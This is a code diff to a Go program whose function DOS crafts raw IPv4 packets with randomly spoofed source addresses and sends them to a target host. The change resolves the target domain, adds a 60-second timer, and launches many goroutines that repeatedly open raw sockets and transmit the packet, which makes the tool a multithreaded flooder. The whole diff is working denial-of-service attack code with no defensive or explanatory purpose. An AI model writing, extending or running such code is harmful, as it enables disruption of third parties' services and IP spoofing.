@@ -5,17 +5,27 @@ import (
 	"math/rand"
 	"net"
 	"os"
+	"sync"
+	"time"
 
 	"github.com/google/gopacket"
 	"github.com/google/gopacket/layers"
 )
 
+var wg sync.WaitGroup
+
 func DOS(target string, port int, threads int) {
+	// get ip from domain
+	targetip, _ := net.LookupIP(target)
+
+	// run for 60 seconds
+	ticker := time.NewTicker(time.Duration(60) * time.Second)
+
 	// create raw packet
 
 	ip := &layers.IPv4{
 		SrcIP: net.ParseIP(generateRandomIP()),
-		DstIP: net.ParseIP(target),
+		DstIP: targetip[0],
 	}
 
 	buf := gopacket.NewSerializeBuffer()
@@ -26,22 +36,33 @@ func DOS(target string, port int, threads int) {
 		os.Exit(1)
 	}
 
-	// create raw socket
-	conn, err := net.Dial("ip4:tcp", target)
-	if err != nil {
-		fmt.Println(err)
-		os.Exit(1)
-	}
+	for i := 0; i < threads; i++ {
+		wg.Add(1)
+		go func() {
+			defer wg.Done()
+			for {
+				select {
+				case <-ticker.C:
+					return
+				default:
+					// create raw socket
+					conn, err := net.Dial("ip4:tcp", target)
+					if err != nil {
+						fmt.Println(err)
+						os.Exit(1)
+					}
 
-	// send packet
-	_, err = conn.Write(buf.Bytes())
-	if err != nil {
-		fmt.Println(err)
-		os.Exit(1)
+					// send packet
+					_, err = conn.Write(buf.Bytes())
+					if err != nil {
+						fmt.Println(err)
+						os.Exit(1)
+					}
+				}
+			}
+		}()
 	}
-
-	// close connection
-	err = conn.Close()
+	wg.Wait()
 
 }
 
